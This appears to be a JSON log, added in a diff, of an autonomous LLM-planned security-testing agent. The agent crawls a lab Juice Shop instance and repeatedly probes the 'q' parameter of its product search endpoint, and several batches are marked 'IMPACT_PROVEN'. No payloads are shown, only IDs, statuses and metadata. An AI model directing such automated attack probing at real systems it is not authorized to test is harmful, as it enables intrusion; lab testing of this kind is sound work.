+          "EV-ACTION_PROBE_001_VERIFICATION-61fb4999275c",
+          "EV-INTENT-66cc5a8da717",
+          "EV-RESULT-00ef6d4b95bb",
+          "EV-INTENT-30c7aec99e16",
+          "EV-RESULT-cfe824cdccfa",
+          "EV-ACTION_PROBE_001_VERIFICATION-6ea1c8375dab",
+          "EV-INTENT-8931a94788cc",
+          "EV-RESULT-89870eefb66c",
+          "EV-INTENT-a257533cde7b",
+          "EV-RESULT-d22d8ee9b2f0",
+          "EV-ACTION_PROBE_001_VERIFICATION-5348de494763",
+          "EV-INTENT-5e4e08ff98de",
+          "EV-RESULT-d71cc9905048",
+          "EV-INTENT-bcede7b29836",
+          "EV-RESULT-8128d9ba8411",
+          "EV-ACTION_PROBE_001_VERIFICATION-f376f9d21122",
+          "EV-INTENT-6a8153537940",
+          "EV-RESULT-ec71c39dc379",
+          "EV-INTENT-eb91a0b47b29",
+          "EV-RESULT-57cb9945f0df",
+          "EV-ACTION_PROBE_001_VERIFICATION-84fceef2f5d2",
+          "EV-INTENT-ba220943cc15",
+          "EV-RESULT-58e508ba7cc9",
+          "EV-INTENT-2259c40d503e",
+          "EV-RESULT-5db14235b0e0",
+          "EV-ACTION_PROBE_001_VERIFICATION-c7fab2b99552"
+        ],
+        "finding_ids": [
+          "FIND-PROBE-84c1215d",
+          "FIND-PROBE-346f429f",
+          "FIND-PROBE-4316dfa4",
+          "FIND-PROBE-47121539",
+          "FIND-PROBE-e0e39b99",
+          "FIND-PROBE-908910ff",
+          "FIND-PROBE-09f35732",
+          "FIND-PROBE-bb984217",
+          "FIND-PROBE-e2f0798a"
+        ],
+        "error": null
+      },
+      {
+        "step_id": "STEP-f5c26bf9-003",
+        "decision": null,
+        "review_id": null,
+        "iteration": 3,
+        "agent_id": "autonomous-runner",
+        "phase": "RECON",
+        "action_id": "ACTION-PROBE-001",
+        "title": "ACTION-PROBE-001 (Iter 3)",
+        "state": "COMPLETED",
+        "is_planned": true,
+        "is_executed": true,
+        "attempt": 1,
+        "depends_on": [
+          "STEP-f5c26bf9-002"
+        ],
+        "waiting_for": null,
+        "hypothesis_id": null,
+        "resource_ref": "/rest/products/search",
+        "parameter_name": "q",
+        "safety_decision": "APPROVED",
+        "safety_reason": "SAFETY_GATE_PASSED",
+        "outcome": "SUCCESS",
+        "started_at_utc": "2026-12-29T04:20:53.870120Z",
+        "ended_at_utc": "2026-12-29T04:21:55.348934Z",
+        "updated_at_utc": "2026-12-29T04:21:55.377233Z",
+        "duration_ms": 557,
+        "tool_call_ids": [
+          "CALL-dff582f9cdb1"
+        ],
+        "evidence_ids": [
+          "EV-INTENT-9f41e7867418",
+          "EV-RESULT-a6a86b5c915c",
+          "EV-INTENT-1dec0c2a5840",
+          "EV-RESULT-13c8aa575a26",
+          "EV-ACTION_PROBE_001_VERIFICATION-77019ae77e71"
+        ],
+        "finding_ids": [
+          "FIND-PROBE-6deefc82"
+        ],
+        "error": null
+      },
+      {
+        "step_id": "STEP-f5c26bf9-004",
+        "decision": null,
+        "review_id": null,
+        "iteration": 4,
+        "agent_id": "autonomous-runner",
+        "phase": "RECON",
+        "action_id": "ACTION-PROBE-001",
+        "title": "ACTION-PROBE-001 (Iter 4)",
+        "state": "FAILED",
+        "is_planned": true,
+        "is_executed": true,
+        "attempt": 1,
+        "depends_on": [
+          "STEP-f5c26bf9-003"
+        ],
+        "waiting_for": null,
+        "hypothesis_id": null,
+        "resource_ref": "/rest/products/search|q",
+        "parameter_name": "q",
+        "safety_decision": "APPROVED",
+        "safety_reason": "SAFETY_GATE_PASSED",
+        "outcome": "FAILURE",
+        "started_at_utc": "2026-12-29T04:21:55.378567Z",
+        "ended_at_utc": "2026-12-29T04:22:40.184998Z",
+        "updated_at_utc": "2026-12-29T04:22:40.191641Z",
+        "duration_ms": 44806,
+        "tool_call_ids": [
+          "CALL-704d78c8490c"
+        ],
+        "evidence_ids": [],
+        "finding_ids": [],
+        "error": null
+      },
+      {
+        "step_id": "STEP-f5c26bf9-005",
+        "decision": null,
+        "review_id": null,
+        "iteration": 5,
+        "agent_id": "autonomous-runner",
+        "phase": "RECON",
+        "action_id": "ACTION-PROBE-001",
+        "title": "ACTION-PROBE-001 (Iter 5)",
+        "state": "FAILED",
+        "is_planned": true,
+        "is_executed": true,
+        "attempt": 1,
+        "depends_on": [
+          "STEP-f5c26bf9-004"
+        ],
+        "waiting_for": null,
+        "hypothesis_id": null,
+        "resource_ref": "/rest/products/search|q",
+        "parameter_name": "q",
+        "safety_decision": "APPROVED",
+        "safety_reason": "SAFETY_GATE_PASSED",
+        "outcome": "FAILURE",
+        "started_at_utc": "2026-12-29T04:22:40.193272Z",
+        "ended_at_utc": "2026-12-29T04:23:30.588391Z",
+        "updated_at_utc": "2026-12-29T04:23:30.597367Z",
+        "duration_ms": 50395,
+        "tool_call_ids": [
+          "CALL-330a264e9880"
+        ],
+        "evidence_ids": [],
+        "finding_ids": [],
+        "error": null
+      },
+      {
+        "step_id": "STEP-f5c26bf9-006",
+        "decision": null,
+        "review_id": null,
+        "iteration": 6,
+        "agent_id": "autonomous-runner",
+        "phase": "RECON",
+        "action_id": null,
+        "title": "Step 6",
+        "state": "COMPLETED",
+        "is_planned": true,
+        "is_executed": true,
+        "attempt": 1,
+        "depends_on": [
+          "STEP-f5c26bf9-005"
+        ],
+        "waiting_for": null,
+        "hypothesis_id": null,
+        "resource_ref": null,
+        "parameter_name": null,
+        "safety_decision": null,
+        "safety_reason": null,
+        "outcome": null,
+        "started_at_utc": "2026-12-29T04:23:30.598387Z",
+        "ended_at_utc": "2026-12-29T04:23:30.599445Z",
+        "updated_at_utc": "2026-12-29T04:23:30.599445Z",
+        "duration_ms": 1,
+        "tool_call_ids": [],
+        "evidence_ids": [],
+        "finding_ids": [],
+        "error": null
+      }
+    ],
+    "reviews": [],
+    "tool_calls": [
+      {
+        "tool_call_id": "CALL-a11862f318ef",
+        "tool_name": "ObservationDrivenDiscovery",
+        "tool_category": "recon",
+        "attempt": 1,
+        "previous_tool_call_id": null,
+        "agent_id": "autonomous-runner",
+        "step_id": "STEP-f5c26bf9-001",
+        "parent_step_id": "STEP-f5c26bf9-001",
+        "action_id": "ACTION-RECON-002",
+        "target": "lab-juice-shop",
+        "config": {
+          "seed_path": "/",
+          "max_pages": 10,
+          "max_depth": 2
+        },
+        "stage": "COMPLETED",
+        "stages_completed": [
+          "CRAWL_PAGE"
+        ],
+        "last_activity": "Discovered 20 endpoint(s) (QUEUE_EXHAUSTED)",
+        "started_at_utc": "2026-12-29T04:20:28.644642Z",
+        "ended_at_utc": "2026-12-29T04:20:28.681455Z",
+        "updated_at_utc": "2026-12-29T04:20:28.681455Z",
+        "duration_ms": 37,
+        "state": "COMPLETED",
+        "is_planned": true,
+        "is_executed": true,
+        "error": null,
+        "metrics": {
+          "pages_visited": 1,
+          "dispatches_made": 1,
+          "forms_found": 3,
+          "inventory_count": 20,
+          "observations_count": 1
+        },
+        "tool_details": {
+          "discovery_status": "COMPLETED",
+          "stop_reason": "QUEUE_EXHAUSTED",
+          "pages": [
+            {
+              "path": "/",
+              "http_status": 200,
+              "depth": 0,
+              "forms_count": 0
+            }
+          ]
+        },
+        "evidence_ids": [
+          "EV-ACTION_RECON_002_SUMMARY-395dbd0a5ecf"
+        ],
+        "finding_ids": []
+      },
+      {
+        "tool_call_id": "CALL-63c1fcb53e38",
+        "tool_name": "FreeFormProbeExecutor",
+        "tool_category": "verifier",
+        "attempt": 1,
+        "previous_tool_call_id": null,
+        "agent_id": "autonomous-runner",
+        "step_id": "STEP-f5c26bf9-002",
+        "parent_step_id": "STEP-f5c26bf9-002",
+        "action_id": "ACTION-PROBE-001",
+        "target": "lab-juice-shop",
+        "config": {
+          "action_id": "ACTION-PROBE-001",
+          "target_id": "lab-juice-shop",
+          "resource_ref": "/rest/products/search",
+          "parameter_name": "q",
+          "hypothesis_id": null
+        },
+        "stage": "COMPLETED",
+        "stages_completed": [
+          "PROBE_PAYLOAD",
+          "PROBE_CONTROL",
+          "PROBE_PAYLOAD",
+          "PROBE_CONTROL",
+          "PROBE_PAYLOAD",
+          "PROBE_CONTROL",
+          "PROBE_PAYLOAD",
+          "PROBE_CONTROL",
+          "PROBE_PAYLOAD",
+          "PROBE_CONTROL",
+          "PROBE_PAYLOAD",
+          "PROBE_CONTROL",
+          "PROBE_PAYLOAD",
+          "PROBE_CONTROL",
+          "PROBE_PAYLOAD",
+          "PROBE_CONTROL",
+          "PROBE_PAYLOAD",
+          "PROBE_CONTROL"
+        ],
+        "last_activity": "FreeFormProbeExecutor: IMPACT_PROVEN",
+        "started_at_utc": "2026-12-29T04:20:48.811351Z",
+        "ended_at_utc": "2026-12-29T04:20:53.751380Z",
+        "updated_at_utc": "2026-12-29T04:20:53.751380Z",
+        "duration_ms": 4936,
+        "state": "COMPLETED",
+        "is_planned": true,
+        "is_executed": true,
+        "error": null,
+        "metrics": {
+          "dispatches_made": 18,
+          "findings_count": 9
+        },
+        "tool_details": {
+          "classification": "IMPACT_PROVEN",
+          "reason": "BATCH: 9 variants, 8 proven; best=IMPACT_PROVEN",
+          "resource_ref": "/rest/products/search",
+          "parameter_name": "q",
+          "probes": [
+            {
+              "stage": "PROBE_PAYLOAD",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 500,
+              "outcome": "FAILURE",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-77c38162c21d",
+              "result_evidence_id": "EV-RESULT-8398121243f3"
+            },
+            {
+              "stage": "PROBE_CONTROL",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 200,
+              "outcome": "SUCCESS",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-743bad6ceb39",
+              "result_evidence_id": "EV-RESULT-8b52cfd4d55c"
+            },
+            {
+              "stage": "PROBE_PAYLOAD",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 200,
+              "outcome": "SUCCESS",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-9c4988221dff",
+              "result_evidence_id": "EV-RESULT-f04f770f0cfb"
+            },
+            {
+              "stage": "PROBE_CONTROL",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 200,
+              "outcome": "SUCCESS",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-e4dec142db3a",
+              "result_evidence_id": "EV-RESULT-c365a90e0e04"
+            },
+            {
+              "stage": "PROBE_PAYLOAD",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 500,
+              "outcome": "FAILURE",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-9c66f98ba35d",
+              "result_evidence_id": "EV-RESULT-a6d64eb1910d"
+            },
+            {
+              "stage": "PROBE_CONTROL",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 200,
+              "outcome": "SUCCESS",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-66135b0fa325",
+              "result_evidence_id": "EV-RESULT-645d3c19830a"
+            },
+            {
+              "stage": "PROBE_PAYLOAD",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 500,
+              "outcome": "FAILURE",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-bd62a0b8e21e",
+              "result_evidence_id": "EV-RESULT-e3783e7f96b3"
+            },
+            {
+              "stage": "PROBE_CONTROL",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 200,
+              "outcome": "SUCCESS",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-6c2455af5fd6",
+              "result_evidence_id": "EV-RESULT-2a254f4a93ca"
+            },
+            {
+              "stage": "PROBE_PAYLOAD",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 500,
+              "outcome": "FAILURE",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-66cc5a8da717",
+              "result_evidence_id": "EV-RESULT-00ef6d4b95bb"
+            },
+            {
+              "stage": "PROBE_CONTROL",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 200,
+              "outcome": "SUCCESS",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-30c7aec99e16",
+              "result_evidence_id": "EV-RESULT-cfe824cdccfa"
+            },
+            {
+              "stage": "PROBE_PAYLOAD",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 500,
+              "outcome": "FAILURE",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-8931a94788cc",
+              "result_evidence_id": "EV-RESULT-89870eefb66c"
+            },
+            {
+              "stage": "PROBE_CONTROL",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 200,
+              "outcome": "SUCCESS",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-a257533cde7b",
+              "result_evidence_id": "EV-RESULT-d22d8ee9b2f0"
+            },
+            {
+              "stage": "PROBE_PAYLOAD",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 500,
+              "outcome": "FAILURE",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-5e4e08ff98de",
+              "result_evidence_id": "EV-RESULT-d71cc9905048"
+            },
+            {
+              "stage": "PROBE_CONTROL",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 200,
+              "outcome": "SUCCESS",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-bcede7b29836",
+              "result_evidence_id": "EV-RESULT-8128d9ba8411"
+            },
+            {
+              "stage": "PROBE_PAYLOAD",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 500,
+              "outcome": "FAILURE",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-6a8153537940",
+              "result_evidence_id": "EV-RESULT-ec71c39dc379"
+            },
+            {
+              "stage": "PROBE_CONTROL",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 200,
+              "outcome": "SUCCESS",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-eb91a0b47b29",
+              "result_evidence_id": "EV-RESULT-57cb9945f0df"
+            },
+            {
+              "stage": "PROBE_PAYLOAD",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 500,
+              "outcome": "FAILURE",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-ba220943cc15",
+              "result_evidence_id": "EV-RESULT-58e508ba7cc9"
+            },
+            {
+              "stage": "PROBE_CONTROL",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 200,
+              "outcome": "SUCCESS",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-2259c40d503e",
+              "result_evidence_id": "EV-RESULT-5db14235b0e0"
+            }
+          ]
+        },
+        "evidence_ids": [
+          "EV-INTENT-77c38162c21d",
+          "EV-RESULT-8398121243f3",
+          "EV-INTENT-743bad6ceb39",
+          "EV-RESULT-8b52cfd4d55c",
+          "EV-ACTION_PROBE_001_VERIFICATION-05e8219f0c88",
+          "EV-INTENT-9c4988221dff",
+          "EV-RESULT-f04f770f0cfb",
+          "EV-INTENT-e4dec142db3a",
+          "EV-RESULT-c365a90e0e04",
+          "EV-ACTION_PROBE_001_VERIFICATION-97310855aa03",
+          "EV-INTENT-9c66f98ba35d",
+          "EV-RESULT-a6d64eb1910d",
+          "EV-INTENT-66135b0fa325",
+          "EV-RESULT-645d3c19830a",
+          "EV-ACTION_PROBE_001_VERIFICATION-6872d15f1943",
+          "EV-INTENT-bd62a0b8e21e",
+          "EV-RESULT-e3783e7f96b3",
+          "EV-INTENT-6c2455af5fd6",
+          "EV-RESULT-2a254f4a93ca",
+          "EV-ACTION_PROBE_001_VERIFICATION-61fb4999275c",
+          "EV-INTENT-66cc5a8da717",
+          "EV-RESULT-00ef6d4b95bb",
+          "EV-INTENT-30c7aec99e16",
+          "EV-RESULT-cfe824cdccfa",
+          "EV-ACTION_PROBE_001_VERIFICATION-6ea1c8375dab",
+          "EV-INTENT-8931a94788cc",
+          "EV-RESULT-89870eefb66c",
+          "EV-INTENT-a257533cde7b",
+          "EV-RESULT-d22d8ee9b2f0",
+          "EV-ACTION_PROBE_001_VERIFICATION-5348de494763",
+          "EV-INTENT-5e4e08ff98de",
+          "EV-RESULT-d71cc9905048",
+          "EV-INTENT-bcede7b29836",
+          "EV-RESULT-8128d9ba8411",
+          "EV-ACTION_PROBE_001_VERIFICATION-f376f9d21122",
+          "EV-INTENT-6a8153537940",
+          "EV-RESULT-ec71c39dc379",
+          "EV-INTENT-eb91a0b47b29",
+          "EV-RESULT-57cb9945f0df",
+          "EV-ACTION_PROBE_001_VERIFICATION-84fceef2f5d2",
+          "EV-INTENT-ba220943cc15",
+          "EV-RESULT-58e508ba7cc9",
+          "EV-INTENT-2259c40d503e",
+          "EV-RESULT-5db14235b0e0",
+          "EV-ACTION_PROBE_001_VERIFICATION-c7fab2b99552"
+        ],
+        "finding_ids": [
+          "FIND-PROBE-84c1215d",
+          "FIND-PROBE-346f429f",
+          "FIND-PROBE-4316dfa4",
+          "FIND-PROBE-47121539",
+          "FIND-PROBE-e0e39b99",
+          "FIND-PROBE-908910ff",
+          "FIND-PROBE-09f35732",
+          "FIND-PROBE-bb984217",
+          "FIND-PROBE-e2f0798a"
+        ]
+      },
+      {
+        "tool_call_id": "CALL-dff582f9cdb1",
+        "tool_name": "FreeFormProbeExecutor",
+        "tool_category": "verifier",
+        "attempt": 1,
+        "previous_tool_call_id": null,
+        "agent_id": "autonomous-runner",
+        "step_id": "STEP-f5c26bf9-003",
+        "parent_step_id": "STEP-f5c26bf9-003",
+        "action_id": "ACTION-PROBE-001",
+        "target": "lab-juice-shop",
+        "config": {
+          "action_id": "ACTION-PROBE-001",
+          "target_id": "lab-juice-shop",
+          "resource_ref": "/rest/products/search",
+          "parameter_name": "q",
+          "hypothesis_id": null
+        },
+        "stage": "COMPLETED",
+        "stages_completed": [
+          "PROBE_PAYLOAD",
+          "PROBE_CONTROL"
+        ],
+        "last_activity": "FreeFormProbeExecutor: IMPACT_PROVEN",
+        "started_at_utc": "2026-12-29T04:21:54.782781Z",
+        "ended_at_utc": "2026-12-29T04:21:55.329769Z",
+        "updated_at_utc": "2026-12-29T04:21:55.329769Z",
+        "duration_ms": 544,
+        "state": "COMPLETED",
+        "is_planned": true,
+        "is_executed": true,
+        "error": null,
+        "metrics": {
+          "dispatches_made": 2,
+          "findings_count": 1
+        },
+        "tool_details": {
+          "classification": "IMPACT_PROVEN",
+          "reason": "BATCH: 1 variants, 1 proven; best=IMPACT_PROVEN",
+          "resource_ref": "/rest/products/search",
+          "parameter_name": "q",
+          "probes": [
+            {
+              "stage": "PROBE_PAYLOAD",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 500,
+              "outcome": "FAILURE",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-9f41e7867418",
+              "result_evidence_id": "EV-RESULT-a6a86b5c915c"
+            },
+            {
+              "stage": "PROBE_CONTROL",
+              "method": "GET",
+              "path": "/rest/products/search",
+              "http_status": 200,
+              "outcome": "SUCCESS",
+              "truncated": false,
+              "intent_evidence_id": "EV-INTENT-1dec0c2a5840",
+              "result_evidence_id": "EV-RESULT-13c8aa575a26"
+            }
+          ]
+        },
+        "evidence_ids": [
+          "EV-INTENT-9f41e7867418",
+          "EV-RESULT-a6a86b5c915c",
+          "EV-INTENT-1dec0c2a5840",
+          "EV-RESULT-13c8aa575a26",
+          "EV-ACTION_PROBE_001_VERIFICATION-77019ae77e71"
+        ],
+        "finding_ids": [
+          "FIND-PROBE-6deefc82"
+        ]
+      },
+      {
+        "tool_call_id": "CALL-704d78c8490c",
+        "tool_name": "FreeFormProbeExecutor",
+        "tool_category": "verifier",
+        "attempt": 1,
+        "previous_tool_call_id": null,
+        "agent_id": "autonomous-runner",
+        "step_id": "STEP-f5c26bf9-004",
+        "parent_step_id": "STEP-f5c26bf9-004",
+        "action_id": "ACTION-PROBE-001",
+        "target": "lab-juice-shop",
+        "config": {
+          "action_id": "ACTION-PROBE-001",
+          "target_id": "lab-juice-shop",
+          "resource_ref": "/rest/products/search|q",
+          "parameter_name": "q",
+          "hypothesis_id": null
+        },
+        "stage": "FAILED",
+        "stages_completed": [],
+        "last_activity": "FreeFormProbeExecutor: INCONCLUSIVE",
+        "started_at_utc": "2026-12-29T04:22:40.172567Z",
+        "ended_at_utc": "2026-12-29T04:22:40.174925Z",
+        "updated_at_utc": "2026-12-29T04:22:40.174925Z",
+        "duration_ms": 2,
+        "state": "FAILED",
+        "is_planned": true,
+        "is_executed": true,
+        "error": "SURFACE_IN_COOLDOWN: this endpoint/parameter/family is cooling down after exhaustion; choose another observed surface",
+        "metrics": {
+          "dispatches_made": 0,
+          "findings_count": 0
+        },
+        "tool_details": {
+          "classification": "INCONCLUSIVE",
+          "reason": "SURFACE_IN_COOLDOWN: this endpoint/parameter/family is cooling down after exhaustion; choose another observed surface",
+          "resource_ref": "/rest/products/search|q",
+          "parameter_name": "q",
+          "probes": []
+        },
+        "evidence_ids": [],
+        "finding_ids": []
+      },
+      {
+        "tool_call_id": "CALL-330a264e9880",
+        "tool_name": "FreeFormProbeExecutor",
+        "tool_category": "verifier",
+        "attempt": 1,
+        "previous_tool_call_id": null,
+        "agent_id": "autonomous-runner",
+        "step_id": "STEP-f5c26bf9-005",
+        "parent_step_id": "STEP-f5c26bf9-005",
+        "action_id": "ACTION-PROBE-001",
+        "target": "lab-juice-shop",
+        "config": {
+          "action_id": "ACTION-PROBE-001",
+          "target_id": "lab-juice-shop",
+          "resource_ref": "/rest/products/search|q",
+          "parameter_name": "q",
+          "hypothesis_id": null
+        },
+        "stage": "FAILED",
+        "stages_completed": [],
+        "last_activity": "FreeFormProbeExecutor: INCONCLUSIVE",
+        "started_at_utc": "2026-12-29T04:23:30.568803Z",
+        "ended_at_utc": "2026-12-29T04:23:30.572046Z",
+        "updated_at_utc": "2026-12-29T04:23:30.572046Z",
+        "duration_ms": 3,
+        "state": "FAILED",
+        "is_planned": true,
+        "is_executed": true,
+        "error": "SURFACE_IN_COOLDOWN: this endpoint/parameter/family is cooling down after exhaustion; choose another observed surface",
+        "metrics": {
+          "dispatches_made": 0,
+          "findings_count": 0
+        },
+        "tool_details": {
+          "classification": "INCONCLUSIVE",
+          "reason": "SURFACE_IN_COOLDOWN: this endpoint/parameter/family is cooling down after exhaustion; choose another observed surface",
+          "resource_ref": "/rest/products/search|q",
+          "parameter_name": "q",
+          "probes": []
+        },
+        "evidence_ids": [],
+        "finding_ids": []
+      }
+    ],
+    "edges": [
+      {
+        "edge_id": "EDGE-DEL-autonomous-runner-llm-planner",
+        "source": "autonomous-runner",
+        "target": "llm-planner",
+        "kind": "delegate",
+        "label": "orchestrates",
+        "state": "NOT_RUN",
+        "active": false,
+        "step_id": null,
+        "tool_call_id": null
+      },
+      {
+        "edge_id": "EDGE-DEP-STEP-f5c26bf9-001-STEP-f5c26bf9-002",
+        "source": "STEP-f5c26bf9-001",
+        "target": "STEP-f5c26bf9-002",
+        "kind": "depends_on",
+        "label": "next",
+        "state": "COMPLETED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-002",
+        "tool_call_id": null
+      },
+      {
+        "edge_id": "EDGE-DEP-STEP-f5c26bf9-002-STEP-f5c26bf9-003",
+        "source": "STEP-f5c26bf9-002",
+        "target": "STEP-f5c26bf9-003",
+        "kind": "depends_on",
+        "label": "next",
+        "state": "COMPLETED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-003",
+        "tool_call_id": null
+      },
+      {
+        "edge_id": "EDGE-DEP-STEP-f5c26bf9-003-STEP-f5c26bf9-004",
+        "source": "STEP-f5c26bf9-003",
+        "target": "STEP-f5c26bf9-004",
+        "kind": "depends_on",
+        "label": "next",
+        "state": "FAILED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-004",
+        "tool_call_id": null
+      },
+      {
+        "edge_id": "EDGE-DEP-STEP-f5c26bf9-004-STEP-f5c26bf9-005",
+        "source": "STEP-f5c26bf9-004",
+        "target": "STEP-f5c26bf9-005",
+        "kind": "depends_on",
+        "label": "next",
+        "state": "FAILED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-005",
+        "tool_call_id": null
+      },
+      {
+        "edge_id": "EDGE-DEP-STEP-f5c26bf9-005-STEP-f5c26bf9-006",
+        "source": "STEP-f5c26bf9-005",
+        "target": "STEP-f5c26bf9-006",
+        "kind": "depends_on",
+        "label": "next",
+        "state": "COMPLETED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-006",
+        "tool_call_id": null
+      },
+      {
+        "edge_id": "EDGE-TOOL-autonomous-runner-CALL-a11862f318ef",
+        "source": "autonomous-runner",
+        "target": "CALL-a11862f318ef",
+        "kind": "invoke_tool",
+        "label": "ObservationDrivenDiscovery",
+        "state": "COMPLETED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-001",
+        "tool_call_id": "CALL-a11862f318ef"
+      },
+      {
+        "edge_id": "EDGE-STEP-TOOL-STEP-f5c26bf9-001-CALL-a11862f318ef",
+        "source": "STEP-f5c26bf9-001",
+        "target": "CALL-a11862f318ef",
+        "kind": "invoke_tool",
+        "label": "attempt 1",
+        "state": "COMPLETED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-001",
+        "tool_call_id": "CALL-a11862f318ef"
+      },
+      {
+        "edge_id": "EDGE-TOOL-autonomous-runner-CALL-63c1fcb53e38",
+        "source": "autonomous-runner",
+        "target": "CALL-63c1fcb53e38",
+        "kind": "invoke_tool",
+        "label": "FreeFormProbeExecutor",
+        "state": "COMPLETED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-002",
+        "tool_call_id": "CALL-63c1fcb53e38"
+      },
+      {
+        "edge_id": "EDGE-STEP-TOOL-STEP-f5c26bf9-002-CALL-63c1fcb53e38",
+        "source": "STEP-f5c26bf9-002",
+        "target": "CALL-63c1fcb53e38",
+        "kind": "invoke_tool",
+        "label": "attempt 1",
+        "state": "COMPLETED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-002",
+        "tool_call_id": "CALL-63c1fcb53e38"
+      },
+      {
+        "edge_id": "EDGE-TOOL-autonomous-runner-CALL-dff582f9cdb1",
+        "source": "autonomous-runner",
+        "target": "CALL-dff582f9cdb1",
+        "kind": "invoke_tool",
+        "label": "FreeFormProbeExecutor",
+        "state": "COMPLETED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-003",
+        "tool_call_id": "CALL-dff582f9cdb1"
+      },
+      {
+        "edge_id": "EDGE-STEP-TOOL-STEP-f5c26bf9-003-CALL-dff582f9cdb1",
+        "source": "STEP-f5c26bf9-003",
+        "target": "CALL-dff582f9cdb1",
+        "kind": "invoke_tool",
+        "label": "attempt 1",
+        "state": "COMPLETED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-003",
+        "tool_call_id": "CALL-dff582f9cdb1"
+      },
+      {
+        "edge_id": "EDGE-TOOL-autonomous-runner-CALL-704d78c8490c",
+        "source": "autonomous-runner",
+        "target": "CALL-704d78c8490c",
+        "kind": "invoke_tool",
+        "label": "FreeFormProbeExecutor",
+        "state": "FAILED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-004",
+        "tool_call_id": "CALL-704d78c8490c"
+      },
+      {
+        "edge_id": "EDGE-STEP-TOOL-STEP-f5c26bf9-004-CALL-704d78c8490c",
+        "source": "STEP-f5c26bf9-004",
+        "target": "CALL-704d78c8490c",
+        "kind": "invoke_tool",
+        "label": "attempt 1",
+        "state": "FAILED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-004",
+        "tool_call_id": "CALL-704d78c8490c"
+      },
+      {
+        "edge_id": "EDGE-TOOL-autonomous-runner-CALL-330a264e9880",
+        "source": "autonomous-runner",
+        "target": "CALL-330a264e9880",
+        "kind": "invoke_tool",
+        "label": "FreeFormProbeExecutor",
+        "state": "FAILED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-005",
+        "tool_call_id": "CALL-330a264e9880"
+      },
+      {
+        "edge_id": "EDGE-STEP-TOOL-STEP-f5c26bf9-005-CALL-330a264e9880",
+        "source": "STEP-f5c26bf9-005",
+        "target": "CALL-330a264e9880",
+        "kind": "invoke_tool",
+        "label": "attempt 1",
+        "state": "FAILED",
+        "active": false,
+        "step_id": "STEP-f5c26bf9-005",
+        "tool_call_id": "CALL-330a264e9880"
+      }
+    ],
+    "planned_scope": {
+      "execution_scope": "cold_start",
+      "mode": "autonomous",
+      "planner": "llm",
+      "control_mode": "AUTONOMOUS",
+      "target_id": "lab-juice-shop",
+      "seed_path": "/",
+      "external_scanners": [],
+      "authenticated_workflow": false,
+      "active_verification": true
+    },
+    "summary": {
+      "agents_total": 2,
+      "agents_active": 0,
+      "steps_total": 6,
+      "steps_completed": 4,
+      "tool_calls_total": 5,
+      "tool_calls_running": 0,
+      "tool_calls_completed": 3,
+      "tool_calls_failed": 2,
+      "findings_count": 10,
+      "evidence_count": 51
+    }
+  },
+  "state": "COMPLETED"
+}
